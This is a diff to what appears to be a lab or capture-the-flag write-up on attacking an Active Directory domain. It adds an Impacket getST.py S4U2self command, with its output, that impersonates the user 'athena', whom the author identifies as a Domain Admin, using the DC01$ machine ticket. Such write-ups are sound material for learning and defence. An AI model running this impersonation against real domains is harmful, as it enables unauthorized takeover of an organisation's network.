@@ -259,5 +259,14 @@ Now i have NT hash and a TGT for the `dc01$` account
 ```python
 ❯❯❯ export KRB5CCNAME=dc01.ccache 
 
+❯❯❯ getST.py -impersonate athena -dc-ip 10.1.224.2 -k -no-pass 'millennium.corp/DC01$' -self -altservice HTTP/DC01.MILLENNIUM.CORP
+Impacket v0.13.1 - Copyright Fortra, LLC and its affiliated companies 
 
+[*] Impersonating athena
+[*] Requesting S4U2self
+[*] Changing service from DC01$@MILLENNIUM.CORP to HTTP/DC01.MILLENNIUM.CORP@MILLENNIUM.CORP
+[*] Saving ticket in athena@HTTP_DC01.MILLENNIUM.CORP@MILLENNIUM.CORP.ccache
 ```
+
+Then i can impersonate the `athena` user, from bloodhound i can see this user is a DA
+
